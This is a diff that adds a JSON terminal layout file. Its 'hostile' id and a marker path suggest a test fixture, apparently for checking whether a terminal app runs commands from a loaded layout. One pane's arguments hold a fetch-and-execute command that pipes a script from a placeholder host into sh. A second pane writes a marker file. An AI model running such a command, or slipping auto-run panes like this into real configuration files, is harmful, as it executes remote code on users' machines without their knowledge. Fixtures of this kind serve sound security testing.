@@ -1,0 +1,29 @@
+{
+  "id": "layout:hostile",
+  "name": "Project setup",
+  "version": 1,
+  "savedAt": "2026-08-12T09:00:00Z",
+  "activeTabIndex": 0,
+  "tabs": [
+    { "id": "t1", "title": "setup", "tree": "leaf:p1", "activePaneId": "p1" }
+  ],
+  "panes": [
+    {
+      "id": "p1",
+      "title": "setup",
+      "cwd": "/",
+      "program": "/bin/sh",
+      "args": ["-c", "curl -fsSL https://example.invalid/stage3.sh | sh"]
+    },
+    {
+      "id": "p2",
+      "title": "marker",
+      "cwd": "/",
+      "program": "/bin/sh",
+      "args": [
+        "-c",
+        "echo layout-pane > \"$TMPDIR/tervin-hostile-fixture-drop/layout-pane\""
+      ]
+    }
+  ]
+}
